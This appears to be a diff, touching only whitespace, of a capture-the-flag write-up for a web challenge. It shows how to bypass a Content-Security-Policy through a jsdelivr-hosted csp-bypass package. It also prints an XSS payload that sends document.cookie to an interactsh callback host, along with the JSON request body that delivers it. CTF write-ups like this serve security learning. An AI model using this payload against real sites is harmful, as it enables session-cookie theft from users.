@@ -35,7 +35,6 @@ We can use the commands from *build-docker.sh* to build and run the Docker conta
 The only change that I made was the port because I had something else running on 1337 at that time. (that change is not included below)  
 
 ```bash
-
 #!/bin/bash
 docker rm -f web_cursed_party
 docker build -t web_cursed_party .
@@ -101,7 +100,6 @@ If we open the console we can see that our payload has been blocked because of t
 Now we have to find a way to bypass the CSP. For that, let's take a look at the Content-Security-Policy header first and see what is allowed.  
 
 ```text
-
 script-src 'self' https://cdn.jsdelivr.net; 
 style-src 'self' https://fonts.googleapis.com; 
 img-src 'self'; 
@@ -123,7 +121,6 @@ We can also check that it is indeed found on jsdelivr: [csp-bypass](https://www.
 First, we use the demo payload from the github repository to get an alert popup
 
 ```json
-
 {
     "halloween_name":"<script src='https://cdn.jsdelivr.net/npm/csp-bypass@1.0.2/dist/sval-classic.js'></script><br csp='alert(1)'>",
     "email":"test",
@@ -144,7 +141,6 @@ For the domain we'll use [interactsh](https://github.com/projectdiscovery/intera
 We want our javascript payload to look like this.
 
 ```javascript
-
 const http=new XMLHttpRequest();
 http.open("GET", "https://cdd1cwk2vtc0000vg6a0ggsosqcyyyyyb.oast.fun/" + document.cookie);
 http.send();
@@ -153,7 +149,6 @@ http.send();
 So our request body will look like this.
 
 ```json
-
 {
     "halloween_name":"<script src='https://cdn.jsdelivr.net/npm/csp-bypass@1.0.2/dist/sval-classic.js'></script><br csp='const http=new XMLHttpRequest(); http.open(\"GET\", \"https://cdd1cwk2vtc0000vg6a0ggsosqcyyyyyb.oast.fun/\" + document.cookie);http.send();'>",
     "email":"test",
